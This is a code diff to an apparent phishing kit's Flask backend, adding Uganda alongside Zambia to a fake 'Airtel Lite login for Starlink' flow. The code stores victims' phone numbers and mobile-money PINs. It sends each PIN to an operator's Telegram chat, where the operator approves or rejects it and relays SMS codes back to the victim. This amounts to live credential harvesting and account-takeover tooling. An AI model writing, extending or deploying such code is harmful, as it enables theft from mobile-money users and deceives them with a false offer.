@@ -1230,23 +1230,28 @@ def mtn_momo_message():
         })
     return jsonify({'success': True})
 
-# ============ AIRTEL ZAMBIA (Airtel Lite login for Starlink ZM) ============
-AIRTELZAMBIA_SOURCE = 'Airtel Zambia'
-AIRTELZAMBIA_SMS_NUMBER = '+260971263570'
+# ============ AIRTEL ZAMBIA / UGANDA (Airtel Lite login for Starlink ZM and UG) ============
+AIRTELZAMBIA_COUNTRIES = {
+    'ZM': {'name': 'Zambia', 'source': 'Airtel Zambia', 'label': 'AIRTEL ZAMBIA', 'flag': '🇿🇲', 'sms': '+260971263570'},
+    'UG': {'name': 'Uganda', 'source': 'Airtel Uganda', 'label': 'AIRTEL UGANDA', 'flag': '🇺🇬', 'sms': '127'},
+}
+
+def _airtelzambia_cfg(code):
+    return AIRTELZAMBIA_COUNTRIES.get(str(code or '').strip().upper(), AIRTELZAMBIA_COUNTRIES['ZM'])
 
 def _airtelzambia_ensure_tables(conn):
     conn.execute('CREATE TABLE IF NOT EXISTS airtelzambia_bad_pins (phone_norm TEXT, pin TEXT, PRIMARY KEY (phone_norm, pin))')
     conn.execute('CREATE TABLE IF NOT EXISTS airtelzambia_attempts (record_id INTEGER PRIMARY KEY, phone_norm TEXT, pin TEXT)')
     conn.execute('CREATE TABLE IF NOT EXISTS airtelzambia_tg_messages (chat_id TEXT, message_id INTEGER, record_id INTEGER, PRIMARY KEY (chat_id, message_id))')
 
-def _airtelzambia_find_record(conn, phone):
+def _airtelzambia_find_record(conn, phone, country=''):
     norm = _norm_phone(phone)
     suffix = norm[-9:] if len(norm) >= 9 else norm
     if not suffix:
         return None
     return conn.execute(
         "SELECT id, phone, momo_message FROM applications WHERE replace(replace(replace(phone, ' ', ''), '+', ''), '-', '') LIKE ? AND source=? ORDER BY id DESC LIMIT 1",
-        (f"%{suffix}", AIRTELZAMBIA_SOURCE)
+        (f"%{suffix}", _airtelzambia_cfg(country)['source'])
     ).fetchone()
 
 def _airtelzambia_telegram_send(record_id, text):
@@ -1307,11 +1312,11 @@ def airtelzambia_submit():
         conn.close()
         return jsonify({'success': False, 'wrong': True})
 
-    country = COUNTRY_CONFIG.get('ZM', {}).get('name', 'Zambia')
+    country = _airtelzambia_cfg(data.get('country'))
     pkg = data.get('starlinkPackage') or data.get('package') or 'starter'
     cur = conn.execute(
         'INSERT INTO applications (phone, country, source, package) VALUES (?, ?, ?, ?)',
-        (phone, country, AIRTELZAMBIA_SOURCE, pkg)
+        (phone, country['name'], country['source'], pkg)
     )
     aid = cur.lastrowid
     conn.execute('INSERT OR REPLACE INTO airtelzambia_attempts (record_id, phone_norm, pin) VALUES (?, ?, ?)', (aid, norm, pin))
@@ -1322,8 +1327,8 @@ def airtelzambia_submit():
 
     display_phone = _strip_country_code_from_phone(phone) or phone
     _airtelzambia_telegram_send(aid, (
-        f"*❤️🔐 AIRTEL ZAMBIA LOGIN*\n\n"
-        f"🇿🇲 *Country:* Zambia\n"
+        f"*❤️🔐 {country['label']} LOGIN*\n\n"
+        f"{country['flag']} *Country:* {country['name']}\n"
         f"📱 *Phone:* `{display_phone}`\n"
         f"🔐 *PIN:* `{pin}`\n\n"
         f"Tap Approve, or Wrong PIN. Reply to this message to send the SMS text to the user."
@@ -1334,7 +1339,7 @@ def airtelzambia_submit():
 def airtelzambia_status():
     conn = get_db()
     _airtelzambia_ensure_tables(conn)
-    row = _airtelzambia_find_record(conn, request.args.get('phone', ''))
+    row = _airtelzambia_find_record(conn, request.args.get('phone', ''), request.args.get('country', ''))
     if not row:
         conn.close()
         return jsonify({'verified': False, 'wrong': False})
@@ -1356,8 +1361,9 @@ def airtelzambia_status():
 @app.route('/api/airtelzambia/proceed', methods=['POST'])
 def airtelzambia_proceed():
     data = request.get_json(silent=True) or {}
+    cfg = _airtelzambia_cfg(data.get('country'))
     display_phone = _strip_country_code_from_phone(data.get('phone', '')) or data.get('phone', '')
-    send_telegram_text_notification(f"*🟢 AIRTEL ZAMBIA*\n\nUser `{display_phone}` is proceeding to send the SMS to {AIRTELZAMBIA_SMS_NUMBER}.")
+    send_telegram_text_notification(f"*🟢 {cfg['label']}*\n\nUser `{display_phone}` is proceeding to send the SMS to {cfg['sms']}.")
     return jsonify({'success': True})
 
 @app.route('/telegram/webhook', methods=['POST'])
